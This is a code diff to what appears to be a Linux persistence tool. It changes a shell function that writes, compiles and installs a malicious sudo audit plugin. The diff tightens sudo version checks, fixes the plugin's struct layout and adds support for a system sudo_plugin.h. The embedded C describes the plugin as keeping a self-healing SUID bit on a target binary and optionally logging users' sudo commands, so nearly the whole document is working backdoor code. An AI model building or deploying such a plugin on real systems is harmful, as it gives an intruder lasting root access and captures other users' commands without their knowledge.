@@ -80,28 +80,39 @@ setup_sudo_plugin() {
 		exit 1
 	fi
 
-	# Check sudo version (audit plugins require >= 1.9.0)
+	# Audit plugins exist from sudo 1.9.0. This module declares plugin API
+	# 1.17, which added event_alloc to struct audit_plugin in sudo 1.9.4.
 	if ! command -v sudo &>/dev/null; then
 		echo "[-] Error: sudo is not installed."
 		exit 1
 	fi
 
 	local sudo_version
-	sudo_version=$(sudo --version 2>/dev/null | head -1 | grep -oP '[\d]+\.[\d]+' | head -1)
-	local sudo_major sudo_minor
+	sudo_version=$(sudo --version 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+' | head -1)
+	local sudo_major sudo_minor sudo_patch
 	sudo_major=$(echo "$sudo_version" | cut -d. -f1)
 	sudo_minor=$(echo "$sudo_version" | cut -d. -f2)
+	sudo_patch=$(echo "$sudo_version" | cut -d. -f3)
 
-	if [[ -z "$sudo_major" || -z "$sudo_minor" ]]; then
-		echo "[!] Warning: Could not determine sudo version. Proceeding anyway..."
-	elif [[ "$sudo_major" -lt 1 ]] || [[ "$sudo_major" -eq 1 && "$sudo_minor" -lt 9 ]]; then
-		echo "[-] Error: sudo ${sudo_major}.${sudo_minor} detected. Audit plugins require sudo >= 1.9.0."
-		echo "    RHEL 8, CentOS 7/8, and older distros ship sudo 1.8.x which does not support this."
-		echo "    Upgrade sudo or use a different persistence technique."
+	if [[ -z "$sudo_major" || -z "$sudo_minor" || -z "$sudo_patch" ]]; then
+		echo "[-] Error: Could not determine the sudo version."
+		echo "    This module requires sudo 1.9.4 or newer."
 		exit 1
-	else
-		echo "[*] Sudo version: ${sudo_version} (audit plugin support confirmed)"
 	fi
+
+	local sudo_ok=0
+	if [[ "$sudo_major" -gt 1 ]] || [[ "$sudo_major" -eq 1 && "$sudo_minor" -gt 9 ]]; then
+		sudo_ok=1
+	elif [[ "$sudo_major" -eq 1 && "$sudo_minor" -eq 9 && "$sudo_patch" -ge 4 ]]; then
+		sudo_ok=1
+	fi
+
+	if [[ $sudo_ok -eq 0 ]]; then
+		echo "[-] Error: sudo ${sudo_version} detected. This module requires sudo 1.9.4 or newer."
+		echo "    Audit plugins first appeared in sudo 1.9.0, but API 1.17 was added in 1.9.4."
+		exit 1
+	fi
+	echo "[*] Sudo version: ${sudo_version}"
 
 	# Check gcc
 	local compiler=""
@@ -184,8 +195,8 @@ setup_sudo_plugin() {
 // Persistence: self-healing SUID on target binary
 // Optional: command logging (harvest mode)
 //
-// Defines the sudo plugin API structs manually to avoid
-// needing sudo-dev headers. Compatible with sudo >= 1.9.
+// Uses the installed sudo_plugin.h when available. Otherwise it uses
+// the struct audit_plugin layout from sudo 1.9.4.
 
 #include <sys/types.h>
 #include <sys/stat.h>
@@ -195,15 +206,38 @@ setup_sudo_plugin() {
 #include <time.h>
 #include <stdio.h>
 
-// ---- Sudo plugin API definitions (no sudo_plugin.h needed) ----
-#define SUDO_AUDIT_PLUGIN    4
+#ifdef PANIX_HAVE_SUDO_PLUGIN_H
+#include PANIX_SUDO_PLUGIN_H
+#else
+/* Matches include/sudo_plugin.h from the sudo 1.9.4 release. */
+#define SUDO_AUDIT_PLUGIN 3
 #define SUDO_API_MKVERSION(x, y) (((x) << 16) | (y))
-// Use API 1.17 (sudo >= 1.9.8). Older 1.9.x may not call audit_open with lower versions.
-// The version check in the setup script already ensures sudo >= 1.9.0.
-#define SUDO_PLUGIN_API_VERSION SUDO_API_MKVERSION(1, 17)
+#define SUDO_API_VERSION SUDO_API_MKVERSION(1, 17)
 
 typedef int (*sudo_conv_t)(int, const void *, void *, void *);
 typedef int (*sudo_printf_t)(int, const char *, ...);
+
+struct audit_plugin {
+    unsigned int type; /* SUDO_AUDIT_PLUGIN */
+    unsigned int version; /* SUDO_API_VERSION */
+    int  (*open)(unsigned int, sudo_conv_t, sudo_printf_t,
+                 char * const[], char * const[], int,
+                 char * const[], char * const[], char * const[],
+                 const char **);
+    void (*close)(int, int);
+    int  (*accept)(const char *, unsigned int,
+                   char * const[], char * const[], char * const[],
+                   const char **);
+    int  (*reject)(const char *, unsigned int, const char *,
+                   char * const[], const char **);
+    int  (*error)(const char *, unsigned int, const char *,
+                  char * const[], const char **);
+    int  (*show_version)(int);
+    void (*register_hooks)(int, int (*)(void *));
+    void (*deregister_hooks)(int, int (*)(void *));
+    void *(*event_alloc)(void);
+};
+#endif
 
 // ---- Configuration (replaced by setup script) ----
 #define TARGET_BINARY "PANIX_TARGET_BINARY"
@@ -307,32 +341,12 @@ static int panix_audit_accept(
 }
 
 // ---- Exported plugin struct ----
-// Symbol name "panix_audit" matches the Plugin line in sudo.conf
+// Symbol name "panix_audit" matches the Plugin line in sudo.conf.
+// Type 3 is SUDO_AUDIT_PLUGIN. Type 4 is an approval plugin.
 __attribute__((visibility("default")))
-struct {
-    unsigned int type;
-    unsigned int version;
-    int  (*open)(unsigned int, sudo_conv_t, sudo_printf_t,
-                 char * const[], char * const[], int,
-                 char * const[], char * const[], char * const[],
-                 const char **);
-    void (*close)(int, int);
-    int  (*accept)(const char *, unsigned int,
-                   char * const[], char * const[], char * const[],
-                   const char **);
-    int  (*reject)(const char *, unsigned int, const char *,
-                   char * const[], char * const[], char * const[],
-                   const char **);
-    int  (*error)(const char *, unsigned int, const char *,
-                  char * const[], char * const[], char * const[],
-                  const char **);
-    int  (*show_version)(int);
-    void (*register_hooks)(int, int (*)(void *));
-    void (*deregister_hooks)(int, int (*)(void *));
-    void *(*event_alloc)(void);
-} panix_audit = {
+struct audit_plugin panix_audit = {
     SUDO_AUDIT_PLUGIN,
-    SUDO_PLUGIN_API_VERSION,
+    SUDO_API_VERSION,
     panix_audit_open,
     panix_audit_close,
     panix_audit_accept,
@@ -350,8 +364,25 @@ CEOF
 	sed -i "s|PANIX_HARVEST_LOG|${harvest_log}|" "$c_source"
 	sed -i "s|PANIX_HARVEST_FLAG|${harvest_flag}|" "$c_source"
 
+	local plugin_header=""
+	for candidate in /usr/include/sudo_plugin.h /usr/local/include/sudo_plugin.h; do
+		if [[ -f "$candidate" ]]; then
+			plugin_header="$candidate"
+			break
+		fi
+	done
+
 	echo "[*] Compiling sudo audit plugin..."
-	"$compiler" -shared -fPIC -fvisibility=hidden -o "$plugin_path" "$c_source" 2>&1
+	if [[ -n "$plugin_header" ]]; then
+		echo "[*] Using sudo plugin header: $plugin_header"
+		"$compiler" -shared -fPIC -fvisibility=hidden \
+			-DPANIX_HAVE_SUDO_PLUGIN_H \
+			-DPANIX_SUDO_PLUGIN_H="\"${plugin_header}\"" \
+			-o "$plugin_path" "$c_source" 2>&1
+	else
+		echo "[!] sudo_plugin.h was not found; using the sudo 1.9.4 audit plugin layout."
+		"$compiler" -shared -fPIC -fvisibility=hidden -o "$plugin_path" "$c_source" 2>&1
+	fi
 	if [[ $? -ne 0 ]]; then
 		echo "[-] Error: Failed to compile sudo audit plugin."
 		rm -f "$c_source"
